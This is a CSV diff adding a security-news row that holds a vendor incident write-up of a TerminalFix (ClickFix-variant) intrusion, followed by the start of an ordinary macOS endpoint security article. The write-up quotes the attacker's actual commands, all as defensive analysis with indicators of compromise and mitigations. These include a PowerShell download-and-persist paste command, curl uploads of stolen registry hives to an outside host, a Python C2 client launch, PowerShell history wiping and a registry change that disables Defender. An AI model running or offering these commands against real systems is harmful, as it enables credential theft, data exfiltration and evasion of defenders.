@@ -1,4 +1,259 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text,Source Type,Sources In Story,Text Status
+907b7ccfe61a,907b7ccfe61a,2026-12-15 14:00 UTC,General Security News,Huntress,Huntress Blog,Endpoint Security; Identity Security Posture Management; Server & Workload Protection,Article,A TerminalFix Lure to Hands-on-Keyboard Intrusion,https://www.huntress.com/blog/terminalfix-lure-hands-on-keyboard-intrusion,"Both are sent to the malware operator's server in the very first request, telling the attacker whether the host is part of an Active Directory environment (and if so, the...","Background
+
+Threat actors continue to find success in ClickFix attacks (and ClickFix variants) as a social engineering method to kickstart their attacks. In a recent incident, attackers used a TerminalFix lure – a prominent ClickFix variant that involves the use of Windows Terminal or PowerShell rather than the Windows Run dialog – as the initial foothold. This attack led to a hands-on-keyboard intrusion involving privilege escalation, credential theft, lateral movement, and multiple layers of persistence.
+
+This attack will be covered over the course of two blogs. In part one, we'll walk through the intrusion end-to-end and its indicators of compromise. In part two, we will examine several interesting aspects of the loader itself, such as a size-preserving patch on a signed binary, a payload encoded in the text of War and Peace, and a command-and-control (C2) channel disguised as bitmap images.
+
+The attack chain at a glance
+
+Figure 1: End-to-end timeline of the intrusion, from the ClickFix paste at 20:39 UTC
+
+The attack chain reflects an all-too-common story: a lure that suggests the target paste something into a Windows Terminal. However, in 2026, we've seen ClickFix attacks and their variants move beyond delivering scripts or loaders, and instead paving the way for attack chains that establish persistence and support reconnaissance and credential theft. After the user pasted the command, it downloaded and ran a signed binary that then sideloaded a malicious DLL and beaconed out to the attacker's server, awaiting instructions. Just over an hour later, a human operator accessed the compromised endpoint. They escalated to SYSTEM and stole registry hives before they moved to another server, disabled Defender, and configured a full desktop interface via RDP.
+
+Initial access: A fake Cloudflare check, pasted Into Windows Terminal
+
+The attack began when the victim visited the site of a legitimate, but compromised, landscape-architecture firm. The site served up a fake Cloudflare ""Verify you are human"" turnstile, aiming to convince the user to open a terminal and to copy-and-paste a malicious command into it.
+
+Shortly after the command was executed, the victim searched Google for ""why would cloudfare terminal,"" trying to make sense of a Cloudflare-branded page that had just told them to use a terminal. This is the same technique Huntress has documented before, most recently in Attackers Abuse ChatGPT Custom GPTs to Deliver RAT via ClickFix and in our breakdown of ClickFix variants. But here, the instructions were different: the paste target was a Windows Terminal rather than the Win+R Run dialog box used in many ClickFix lures.
+
+Because the lure directed the user to the Windows Terminal, the process chain runs wt.exe -> WindowsTerminal.exe -> powershell.exe, as opposed to explorer.exe -> powershell.exe. The wt.exe binary is launched through the WindowsApps execution alias, which re-parents the process away from Explorer. This causes regular ClickFix detection, based on ""PowerShell spawned by explorer.exe,"" to miss this activity. It also makes the activity harder to detect than a typical Win+R command, which passes the malicious command to cmd.exe or PowerShell as an argument instead of having the user paste the command directly. The pasted command can still be recovered in full from the PSReadLine log file.
+
+# --- visible to the victim --- cls; Write-Host ""[$(Get-Date -Format 'HH:mm:ss')] Starting Cloudflare verification..."" -ForegroundColor Cyan; # --- runs in a windowless conhost --- saps conhost -Args '--headless','powershell','-c',"" iwr -Uri ('hxxps://cloudredirect[.]online/get_verify?i=78XX&a=' + ([Uri]::EscapeDataString((Get-CimInstance Win32_ComputerSystem).Domain)) + '&b=' + ((Get-CimInstance Win32_ComputerSystem).PartOfDomain)) -OutF '$($pwd)\251.zip' -UseB; Add-Type -A System.IO.Compression.FileSystem; [IO.Compression.ZipFile]::ExtractToDirectory('$($pwd)\251.zip','$($pwd)\251'); attrib +h +s '$($pwd)\251'; sp 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Run' -na 'snowflake' -val '$($pwd)\251\bin.exe'; saps -F '$($pwd)\251\bin.exe' -Wo '$($pwd)\251'; sleep 60; iwr -Uri ('hxxps://cloudredirect[.]online/debug_info?i=78XX&a=' + ([Uri]::EscapeDataString((Get-CimInstance Win32_ComputerSystem).Domain)) + '&runned=' + ([bool](tasklist|findstr changepk)) + '&dir=' + ([Uri]::EscapeDataString(((Get-ChildItem -EA 0 '$($pwd)\251' | ForEach-Object {""""`$(`$_.Name),`$(`$_.Length)""""}) -join '|')))) ""; # --- visible to the victim --- Write-Host ""[OK] Verification finished at $(Get-Date -Format 'HH:mm:ss')"" -ForegroundColor Green; Write-Host ""I am not a robot - Cloudflare ID: d0a0418f20770f67"" -ForegroundColor Green
+
+Figure 2: The payload, recovered from PSReadLine history, commented, defanged, and redacted.
+
+This payload had some thought put into it to appear legitimate and alleviate any suspicions. Let's read it as the victim would experience it:
+
+The leading cls wipes the visible scrollback, setting the terminal up for the fake Cloudflare verification sequence to follow.
+
+Three Write-Host lines (in cyan and green) bracket the payload, with explicit messages built for the target to convey credibility:
+
+A Starting Cloudflare verification… message appeared
+
+It then waited 60 seconds
+
+A [OK] Verification finished line appeared
+
+A fake Cloudflare ID: d0a0418f2XXXXX message appeared
+
+Behind the scenes, conhost.exe does four additional things to carry out its objective:
+
+Start another hidden, headless PowerShell window to run further commands
+
+Download 251.zip from the delivery server
+
+Extract it to a 251\ folder
+
+Hide the folder with attrib +h +s
+
+Set an HKCU\...\Run value named snowflake pointing at the extracted bin.exe
+
+Figure 3: The resulting conhost.exe executed by the TerminalFix command
+
+Interestingly, some recon happens before any payload actually lands, as the download URL includes get_verify?i=78XX&a=<AD domain>&b=<join status>. The a= parameter carries the Active Directory domain name, while the b= parameter gets the domain-join status.
+
+Both are sent to the malware operator's server in the very first request, telling the attacker whether the host is part of an Active Directory environment (and if so, the organisation's domain name) before sending any malware over. That information helps them identify potentially valuable enterprise systems (and the domain-join status helps distinguish managed corporate endpoints from personal devices), allowing them to tailor potential follow-on activity. We have seen checks like this in the past with SocGolish, for instance, where threat actors change what malware they serve depending on the domain-join status of the victim (although in this attack chain we cannot confirm that behaviour).
+
+The backdoor is open
+
+The bin.exe executable then ran as a standard user, sideloaded its malicious DLL, and beaconed out, waiting for the attacker to give it a task.
+
+Figure 4: bin.exe signature along with sideloaded DLL's files
+
+The payload then sat idle for about an hour. That pause points to the possibility of a human operator following up manually, since a self-contained toolkit would have continued straight away. The install itself looked fully scripted and finished in six seconds, but the activity that followed bears all the hallmarks of hands-on-keyboard intrusion.
+
+For the malware nerds: This loader-and-RAT combo is super interesting, and I'm going to break it down in detail in part 2. As a teaser, it included a real, signed commercial binary, a DLL with a three-byte patch, a payload written in the text of War and Peace, and a command-and-control (C2) channel made of valid bitmap images.
+
+Escalation: Hands-on-keyboard
+
+When the threat actor eventually did pick up access, the sequence of events that followed was methodical and disciplined. First, they fired a cluster of reconnaissance commands in a one-second burst:
+
+net user /domain
+
+nltest /dclist:
+
+nltest /domain_trusts
+
+net group ""domain admins"" /domain
+
+Figure 5: Enumeration deployed by bin.exe
+
+These commands enumerated the domain user accounts, the domain controllers, the domain trusts, and the domain admins.
+
+The operator then hid three staging folders named after backup vendors: CommvaultCompleteBackup, ArcserveUDP and AzureRecoveryServices, each hidden with attrib +h +s. Here, the attack chain likely used backup-vendor names so that a SYSTEM service pointing at C:\ProgramData\<folder name>\ would appear to be normal to an administrator glancing at a process list.
+
+Figure 6: Staging folders deployed by bin.exe
+
+Next, the threat actor appeared to capture a screenshot of the user's screen. They used PowerShell's Add-Type cmdlet to compile a C# payload on the fly. Behind the scenes, PowerShell wrote the source to %TEMP% and invoked csc.exe, which spawned cvtres.exe within a fraction of a second. The resulting assembly was then loaded into the powershell.exe process and executed, and the temporary files were cleaned up (a sequence commonly associated with on-the-fly C# compilation through PowerShell).
+
+The screen capture was written to %TEMP%\ss.png, and curl.exe -T ... https://qurl[.]sh -k uploaded it to the exfiltration endpoint with TLS verification disabled. Whatever was on the user's screen at that moment (open documents, sensitive information, or simply confirmation that no one was using the system) provided the adversary with useful information.
+
+Figure 7: Exfiltration of image by bin.exe
+
+The operator hit a permissions speed bump at this point, so they fired eight consent.exe UAC prompts in under 40 seconds. One minute after the last prompt, a PowerShell process running C:\Users\Public\1.ps1 was observed with an elevated token under the compromised user's account. This suggests that one of the prompts was approved. The user relaunched bin.exe from C:\ProgramData\ArcserveUDP\ with administrative rights.
+
+Figure 8: Privilege escalation by bin.exe
+
+A minute later, the threat actor checked their work with tasklist | findstr bin.exe, and then used the new admin rights to make the jump permanent, creating a task named ArcserveUDP running bin.exe every 60 minutes as SYSTEM.
+
+Figure 9: Creation of persistence by elevated bin.exe
+
+Roughly two minutes later, the first task dispatched under the persistent implant ran the following:
+
+Compress-Archive -Path ""C:\Users\Public\*.hive"" -DestinationPath ""C:\Users\Public\123.zip"" cmd /c curl -T C:\Users\Public\123.zip https://qurl.sh -k del C:\Users\Public\123.zip del C:\Users\Public\*.hive
+
+This archives, uploads, and deletes the registry hive files that they staged in C:\Users\Public, which is a common credential theft tactic by threat actors. The previous privilege escalation was necessary because SAM and SECURITY are unreadable by a standard user.
+
+The consequences of a hive dump like this can be severe. The SAM and SYSTEM hives could expose local NTLM hashes on the workstation. Depending on password strength, those hashes may be cracked offline, and regardless of strength they can be used directly in pass-the-hash attacks against any system that shares the same local credentials.
+
+SECURITY yielded LSA secrets in cleartext, including cached domain credentials and service-account passwords, while SYSTEM carried the DPAPI machine key (the cryptographic key used by the Data Protection API to encrypt data).
+
+Finally, the script deleted both the archive and the staged hives immediately after they were uploaded to the operator's infrastructure.
+
+Shortly thereafter, an independent C2 channel appeared:
+
+pythonw.exe client.py --server forest-pet[.]com --port 443 --uuid 7135e58a-... --debug
+
+Figure 10: Creation of Python-based C2 implant by elevated/persistent bin.exe
+
+The operator then launched a windowless Python client that identified itself with a UUID, presented a certificate (consistent with certificate pinning), and connected to a server on port 443. This gave them a second access path, so killing the bin.exe implant alone would not have evicted them. We'll return to this tool in part two; however, it matches a tool that tunnels traffic over WebSocket over TLS. A tool of this kind lets an operator reach internal hosts through the victim while blending in with ordinary encrypted web traffic. That helps it pass through environments that allow outbound HTTPS and evade some network controls.
+
+Next, the operator ran ipconfig /all, which returned the workstation's IP address, subnet, default gateway, DNS servers and DNS suffix. They then ran nslookup 1, which provides the name and address of the DNS server the host is using. On a domain-joined network, that is usually the domain controller. Combined with the nltest /dclist: output from earlier, the operator now knew where the domain controllers were and the address range the workstation sat in. With the Python tunnel already in place and an offline copy of the SYSTEM hives, they now had what they needed to move on to the next host.
+
+Figure 11: Elevated/persistent bin.exe identifying targets for lateral movement
+
+Lateral movement and Service Accounts
+
+Up to this point, everything happened on the user's workstation. However, nine minutes after obtaining the registry hives, the threat actor targeted a second system: a server on the same subnet.
+
+The first thing the server saw was a successful network logon originating from the workstation's IP address, using the server's own built-in local Administrator account.
+
+The authentication used NTLM instead of Kerberos, and there were no preceding failed attempts. This is consistent with a stolen hash being replayed (rather than a password being guessed), although the logon alone cannot rule out use of the correct plaintext password. The workstation's previously stolen SAM hive (paired with the SYSTEM hive) is a likely source of this activity. This explanation requires the two machines to share the same local Administrator password.
+
+Although the traffic came from the workstation's IP, the attacker's tools did not run on the workstation; it was simply used to proxy into the network. Later in the session, the operator's own machine name was leaked through the server's logon events, even though the source IP was still the workstation's. The operator was working from their own machine and tunnelling through the python implant they had placed on the compromised workstation.
+
+With local admin access on the server already in hand, the operator tried for more. Within the span of a few seconds, they attempted to use three domain accounts to gain access: the domain Administrator and two of the managed service provider's own service accounts. Luckily, all three failed.
+
+Denied at the domain level, the threat actor used what worked. Impacket's smbexec began polling from the local Administrator account with a redirected output file, \\127.0.0.1\ADMIN$\__<numbers>. This happened 129 times in half-second intervals. Defender flagged this as VirTool:Win32/Impacket.D and removed it 18 seconds later (this was the first time Defender flagged anything during this attack). The polling carried on for another 42 seconds regardless. The operator then switched to an interactive Windows Remote Management (WinRM) session as the same local Administrator, before establishing an interactive RDP desktop session.
+
+Figure 12: Enumeration via WinRM
+
+The Operator's Session, Broken Down
+
+The legacy Windows PowerShell event log, EID 800, captured 357 records of the operator's WinRM session, allowing us to recover the WinRM session almost in full. Script Block Logging was not enabled, but the old channel caught it anyway.
+
+22:44:49 quser #Is anyone else active? 22:44:58 ping -n 1 externalfavicons.online #45.86.231.4 22:45:08 exit 22:45:44 [client upload] -> C:\Users\Public\1.ps1 22:46:17 C:/Users/Public/1.ps1 SUCCESS: The scheduled task ""VeritasAltaRecoveryVault"" has successfully been created. 22:46:30 [Microsoft.PowerShell.PSConsoleReadLine]::ClearHistory() ; Clear-History ; Remove-Item (Get-PSReadlineOption).HistorySavePath -Force 22:46:42 del C:/Users/Public/1.ps1 ; dir C:/Users/Public 22:46:44 [history wipe, repeated] 22:46:47 exit 22:49:19 [client upload] -> C:\Users\Public\0.ps1 22:49:25 C:/Users/Public/0.ps1 #RegSaveKey dump of SAM/SYSTEM/SECURITY 22:50:06 Compress-Archive ... ; cmd /c curl -T ; C:\Users\Public\123.zip https://qurl.sh -k ; del ...123.zip ; del ...*.hive # stray ';' -- upload never runs, zip opened via Explorer, hives deleted 22:50:37 C:/Users/Public/0.ps1 #hives dumped again) 22:50:48 Compress-Archive -Path ""C:\Users\Public\*.hive"" -DestinationPath ""C:\Users\Public\123.zip"" 22:50:56 cmd /c curl -T ; C:\Users\Public\123.zip https://qurl.sh -k #same typo) 22:51:31 cmd /c curl -T C:\Users\Public\123.zip https://qurl.sh -k #Success - uploaded 123.zip (3.8 MB)) 22:51:44 del C:\Users\Public\123.zip ; del C:\Users\Public\*.hive ; dir ... 22:51:58 del C:\Users\Public\0.ps1 ; dir C:\Users\Public 22:52:06 [history wipe, third time in this session] 22:52:08 exit
+
+A few things stood out. The hive dump performed here appears to be the same technique observed earlier, so it's likely the attacker was still trying to obtain credentials from the newly compromised host.
+
+Looking into their hive dumping script, it includes a compiled C# RegSaveKey P/Invoke using SeBackupPrivilege. This shows why reg save and file-access auditing events didn't exist when we looked earlier: the dump never touched a command-line tool.
+
+A repeated (get-location).path after each command indicates this is via a tooling wrapper rather than a raw shell. On the server, the exfiltration took three attempts. In the first two, a stray semicolon cut the curl command short, and on the second, PowerShell treated the archive path as its own command and opened the zip in Explorer. The third attempt succeeded. This points to a human operator typing these commands by hand.
+
+The threat actor cleared PSReadLine history four separate times on the server, although we were able to read the Windows PowerShell event log. Funnily enough, they never ran the cleanup on the workstation, so the entire PowerShell command sat in plaintext in the user's PSReadLine file; social-engineering banners, fake Cloudflare IDs, and all.
+
+Finally, the exfiltration upload also handed us a live lead (redacted). In it, the curl stdout was captured verbatim:
+
+✓ Success - uploaded 123.zip (3.8 MB) Expires in 1 day or after 1 download, whichever comes first You can download your file at https://qurl[.]sh/a1da512073XXXXXX/123.zip
+
+123.zip contains the three server hives. The 1 download clause is also an interesting advertised expiry in this incident.
+
+The operator's final action before the attack was contained was to disable Defender at the keyboard:
+
+reg add ""HKLM\SOFTWARE\Policies\Microsoft\Windows Defender"" /v DisableAntiSpyware /t REG_DWORD /d 1 /f
+
+Hidden backup-vendor folders, hourly SYSTEM persistence, domain-admin and trust enumeration, credential theft, and Defender tampering are all standard staging profiles that often precede ransomware.
+
+Part two will show that this toolkit is the documented pre-ransomware tradecraft, although the intrusion was contained before the actor could reach the next stage of the attack.
+
+Mitigation Guidance and Remediations
+
+Catch the paste before it becomes a foothold
+
+For the love of all things holy, please train your users to spot ClickFix and social engineering attempts before they become a much larger issue. In addition to this:
+
+Alert on any instances of headless conhost (conhost.exe --headless) launching PowerShell with a download cradle (iwr/Invoke-WebRequest). This fires regardless of whether the user was steered into wt.exe, explorer.exe or the Run dialog box, so it survives ClickFix parent-process variations.
+
+Hunt PSReadLine history org-wide for the following lure strings. These are template constants. In contrast, per-session values like the folder name 251, the Run-key name snowflake, and the fake Cloudflare ID are not useful indicators because they are regenerated for each victim.
+
+I am not a robot - Cloudflare ID:
+
+get_verify?i=
+
+debug_info?i=
+
+&runned=
+
+Consider restricting or blocking wt.exe for standard users via AppLocker or WDAC.
+
+Shut the persistence down
+
+Generate an alert when attrib +h +s is applied to a folder in C:\ProgramData\ or a user profile root.
+
+Treat hive theft as full local-credential compromise
+
+With SAM plus SYSTEM, the attacker holds every local NTLM hash on the host, and those hashes can be used in pass-the-hash attacks. Reset every local account on the affected host, or rebuild it, and reset any account across the environment that shares a password with that host's local admin.
+
+SECURITY exposes LSA secrets, which can include cleartext passwords for accounts configured on the host, the machine account secret, and cached domain credentials. Reset all service accounts configured on the host, rotate its machine account password, and reset the passwords of any domain users who logged on to it. Cached domain credentials can't be used for pass-the-hash, but they can be cracked offline.
+
+Conclusion
+
+None of the individual moves here is novel. ClickFix, DLL sideloading, hive theft, pass-the-hash, and Impacket are all well documented. One aspect of this attack that stood out was the timeframe: roughly two hours passed between the pasted command to the stolen server credentials, lateral movement, and multiple layers of persistence.
+
+The malware itself deserves a closer look than an incident write-up can give it. The binary the victim ran was a real, signed commercial product. The payload was hidden within what appears to be a text file of ordinary English words, while the C2 channel was disguised as a stream of valid bitmap images.
+
+But all that is a story for part two, which will be released on December 16.
+
+Indicators of Compromise (IOCs)
+
+Network / Infrastructure
+
+Item
+
+Description
+
+cloudredirect[.]online
+
+ClickFix delivery panel. URI shape /get_verify?i=<id>&a=<AD domain>&b=<join status>.
+
+forest-pet[.]com
+
+Second C2 channel (TLS/443, certificate-pinned, per-victim UUID).
+
+qurl[.]sh
+
+Exfiltration endpoint. Expires uploads after one day or one download.
+
+Disk and Memory Artifacts
+
+Item
+
+Description
+
+bin.exe
+
+SHA256: 2e9bc1f375a9ef303c034cb02b3c0365c8099c363c5369c1e5604afa3f74735e
+
+Loader host (all three copies, both hosts). A clean, signed commercial binary.
+
+Registry Key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run value = snowflake
+
+Persistence mechanism.
+
+Path: C:\ProgramData\{ArcserveUDP, VeritasAltaRecoveryVault, CommvaultCompleteBackup, AzureRecoveryServices}\
+
+Hidden (+h +s) backup-vendor-themed staging directories, ArcserveUDP with an hourly SYSTEM task.
+
+File Path: hidden 3-digit folder in the profile root (e.g. 251\)
+
+Per-session extraction folder for the toolkit.
+
+File Path: C:\Users\Public\python\{python.exe, pythonw.exe, client.py, cert.pem}
+
+Staged Python interpreter and second C2 client.
+
+These IOCs are shared with detection-relevant context. The loader internals, the C2 channel and the full campaign infrastructure will be covered in part two.",first-party,1,full
 eef5490e28f3,eef5490e28f3,2026-12-14 17:00 UTC,General Security News,Huntress,Huntress Blog,Endpoint Security; Identity Security Posture Management,Article,Mac Endpoint Security: How It Works & Its Limits,https://www.huntress.com/blog/endpoint-security-in-a-macos-world,"That malware is designed to steal the passwords and login credentials your team uses every day, and Apple’s built-in protections only go so far against it","macOS’s endpoint security is how businesses protect their Macs from threats like infostealers and fake installers. Every Mac ships with built-in protections, like Gatekeeper and XProtect, that block a lot of known malware. Security tools built on Apple’s Endpoint Security API can see what’s happening on each Mac, like processes launching or files changing, and stop suspicious activity.
 
 For years, Mac endpoint security sat low on most businesses’ priority lists because attackers focused on Windows. As Macs have become standard work devices, threat actors have shifted their attention to them.
